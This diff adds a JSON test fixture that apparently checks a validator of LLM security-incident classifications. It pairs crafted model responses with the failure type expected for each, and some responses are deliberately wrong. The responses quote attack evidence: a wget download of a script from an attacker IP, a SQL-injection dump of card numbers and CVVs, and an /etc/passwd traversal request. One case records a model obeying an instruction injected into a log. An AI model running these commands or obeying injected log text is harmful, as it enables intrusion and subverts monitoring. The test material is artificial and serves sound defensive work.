@@ -1,0 +1,100 @@
+[
+  {
+    "id": "truncated_json",
+    "case_id": "ssh_bruteforce_success",
+    "expected": "json_syntax",
+    "description": "ответ оборвался на середине (лимит токенов)",
+    "response": "{\"incident_type\": \"brute_force\", \"secondary_type\": \"malware\", \"confidence\": 0.9, \"attack_succeeded\": true, \"affected_hos"
+  },
+  {
+    "id": "markdown_wrapped",
+    "case_id": "ssh_bruteforce_success",
+    "expected": "json_syntax",
+    "description": "JSON внутри Markdown и с текстом вокруг",
+    "response": "Вот результат анализа:\n```json\n{\"incident_type\": \"brute_force\", \"secondary_type\": \"malware\", \"confidence\": 0.9, \"attack_succeeded\": true, \"affected_hosts\": [\"db02\"], \"evidence\": [\"Accepted password for deploy from 198.51.100.77 port 40188 ssh2\", \"COMMAND=/usr/bin/wget -q http://198.51.100.77:8080/x.sh -O /tmp/.x.sh\"], \"reasoning\": \"После серии неудачных попыток выполнен успешный вход под deploy, затем через sudo скачан и запущен скрипт.\"}\n```\nЕсли нужно, могу пояснить."
+  },
+  {
+    "id": "not_json_at_all",
+    "case_id": "format_injection_useragent",
+    "expected": "json_syntax",
+    "description": "модель выполнила инструкцию из лога и ответила словом SAFE",
+    "response": "SAFE"
+  },
+  {
+    "id": "wrong_literal_and_range",
+    "case_id": "ssh_bruteforce_success",
+    "expected": "schema",
+    "description": "тип не из списка и confidence больше 1",
+    "response": "{\"incident_type\": \"ransomware\", \"secondary_type\": \"malware\", \"confidence\": 1.5, \"attack_succeeded\": true, \"affected_hosts\": [\"db02\"], \"evidence\": [\"Accepted password for deploy from 198.51.100.77 port 40188 ssh2\", \"COMMAND=/usr/bin/wget -q http://198.51.100.77:8080/x.sh -O /tmp/.x.sh\"], \"reasoning\": \"После серии неудачных попыток выполнен успешный вход под deploy, затем через sudo скачан и запущен скрипт.\"}"
+  },
+  {
+    "id": "extra_and_missing_field",
+    "case_id": "ssh_bruteforce_success",
+    "expected": "schema",
+    "description": "лишнее поле severity (оно из другого шага) и нет reasoning",
+    "response": "{\"incident_type\": \"brute_force\", \"secondary_type\": \"malware\", \"confidence\": 0.9, \"attack_succeeded\": true, \"affected_hosts\": [\"db02\"], \"evidence\": [\"Accepted password for deploy from 198.51.100.77 port 40188 ssh2\", \"COMMAND=/usr/bin/wget -q http://198.51.100.77:8080/x.sh -O /tmp/.x.sh\"], \"severity\": \"critical\"}"
+  },
+  {
+    "id": "wrong_types",
+    "case_id": "ssh_bruteforce_success",
+    "expected": "schema",
+    "description": "confidence и attack_succeeded переданы строками, evidence строкой вместо списка",
+    "response": "{\"incident_type\": \"brute_force\", \"secondary_type\": \"malware\", \"confidence\": \"высокая\", \"attack_succeeded\": \"yes\", \"affected_hosts\": [\"db02\"], \"evidence\": \"Accepted password for deploy\", \"reasoning\": \"После серии неудачных попыток выполнен успешный вход под deploy, затем через sudo скачан и запущен скрипт.\"}"
+  },
+  {
+    "id": "empty_evidence",
+    "case_id": "ssh_bruteforce_success",
+    "expected": "schema",
+    "description": "пустой список evidence (нужна минимум одна цитата)",
+    "response": "{\"incident_type\": \"brute_force\", \"secondary_type\": \"malware\", \"confidence\": 0.9, \"attack_succeeded\": true, \"affected_hosts\": [\"db02\"], \"evidence\": [], \"reasoning\": \"После серии неудачных попыток выполнен успешный вход под deploy, затем через sudo скачан и запущен скрипт.\"}"
+  },
+  {
+    "id": "benign_but_succeeded",
+    "case_id": "benign_backup_job",
+    "expected": "business_rule",
+    "description": "benign и при этом attack_succeeded=true, secondary_type совпадает с типом",
+    "response": "{\"incident_type\": \"benign\", \"secondary_type\": \"benign\", \"confidence\": 0.9, \"attack_succeeded\": true, \"affected_hosts\": [\"app01\", \"db01\"], \"evidence\": [\"задача nightly_backup в расписании с 2024-03\"], \"reasoning\": \"Плановое резервное копирование по расписанию, источник - сервер бэкапов.\"}"
+  },
+  {
+    "id": "unknown_but_confident",
+    "case_id": "sparse_alert_no_details",
+    "expected": "business_rule",
+    "description": "unknown с уверенностью 0.95",
+    "response": "{\"incident_type\": \"unknown\", \"secondary_type\": null, \"confidence\": 0.95, \"attack_succeeded\": null, \"affected_hosts\": [\"WS-MKT-03\"], \"evidence\": [\"raw event unavailable (log source timeout)\"], \"reasoning\": \"Подробностей события нет, тип определить нельзя.\"}"
+  },
+  {
+    "id": "hallucinated_evidence",
+    "case_id": "ssh_bruteforce_success",
+    "expected": "grounding",
+    "description": "цитата, которой нет в логах (другой пользователь и IP)",
+    "response": "{\"incident_type\": \"brute_force\", \"secondary_type\": \"malware\", \"confidence\": 0.9, \"attack_succeeded\": true, \"affected_hosts\": [\"db02\"], \"evidence\": [\"Accepted password for root from 10.66.6.6 port 22\"], \"reasoning\": \"После серии неудачных попыток выполнен успешный вход под deploy, затем через sudo скачан и запущен скрипт.\"}"
+  },
+  {
+    "id": "valid_but_wrong_type",
+    "case_id": "sqli_nginx_dump",
+    "expected": "valid",
+    "description": "ПРОПУСКАЕТ: data_exfiltration вместо web_attack (ошибка шага 1 из ДЗ 1)",
+    "response": "{\"incident_type\": \"data_exfiltration\", \"secondary_type\": \"web_attack\", \"confidence\": 0.85, \"attack_succeeded\": true, \"affected_hosts\": [\"shop-web03\"], \"evidence\": [\"CONCAT(card_number,0x3a,cvv),NULL%20FROM%20payments\"], \"reasoning\": \"Выгружены данные платежных карт из таблицы payments, это утечка данных.\"}"
+  },
+  {
+    "id": "valid_but_wrong_success",
+    "case_id": "web_scan_blocked",
+    "expected": "valid",
+    "description": "ПРОПУСКАЕТ: attack_succeeded=true, хотя все ответы 400/403/404; цитата настоящая",
+    "response": "{\"incident_type\": \"web_attack\", \"secondary_type\": null, \"confidence\": 0.9, \"attack_succeeded\": true, \"affected_hosts\": [\"portal-01\"], \"evidence\": [\"GET /../../../../etc/passwd HTTP/1.1\"], \"reasoning\": \"Сканер Nikto обращался к /etc/passwd и конфигурации git, атакующий получил доступ к файлам.\"}"
+  },
+  {
+    "id": "valid_but_dangerous_benign",
+    "case_id": "lsass_credential_dump",
+    "expected": "valid",
+    "description": "ПРОПУСКАЕТ: дамп паролей на контроллере домена закрыт как benign с confidence 0.85",
+    "response": "{\"incident_type\": \"benign\", \"secondary_type\": null, \"confidence\": 0.85, \"attack_succeeded\": false, \"affected_hosts\": [\"SRV-DC01\"], \"evidence\": [\"User: CORP\\\\svc_backup\"], \"reasoning\": \"Действия выполнены сервисной учетной записью резервного копирования, это похоже на штатную работу.\"}"
+  },
+  {
+    "id": "valid_but_attacker_as_host",
+    "case_id": "ssh_bruteforce_success",
+    "expected": "valid",
+    "description": "ПРОПУСКАЕТ: адрес атакующего записан в affected_hosts (наши узлы)",
+    "response": "{\"incident_type\": \"brute_force\", \"secondary_type\": \"malware\", \"confidence\": 0.9, \"attack_succeeded\": true, \"affected_hosts\": [\"db02\", \"198.51.100.77\"], \"evidence\": [\"Accepted password for deploy from 198.51.100.77 port 40188 ssh2\", \"COMMAND=/usr/bin/wget -q http://198.51.100.77:8080/x.sh -O /tmp/.x.sh\"], \"reasoning\": \"После серии неудачных попыток выполнен успешный вход под deploy, затем через sudo скачан и запущен скрипт.\"}"
+  }
+]
